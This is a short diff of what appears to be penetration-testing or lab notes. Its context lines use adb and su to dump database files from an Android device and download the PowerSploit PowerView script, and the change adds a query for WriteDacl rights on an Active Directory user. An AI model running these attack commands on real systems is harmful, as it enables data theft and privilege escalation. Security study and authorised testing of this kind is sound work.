@@ -46,4 +46,6 @@ adb shell su -c 'for f in $(find /data /sdcard -name "*.db" 2>/dev/null); do sql
 IWR https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1 -OutFile C:\Users\Public\PowerView.ps1
 Get-Command Get-DomainObjectAcl
 
-Select-String -Path C:\Users\Public\PowerView.ps1 -Pattern "function Get-DomainObjectAcl"
+Get-DomainObjectAcl -Identity Amelie -ResolveGUIDs |
+Where-Object {$_.ActiveDirectoryRights -match "WriteDacl"} |
+Select-Object SecurityIdentifier, ActiveDirectoryRights, ObjectDN
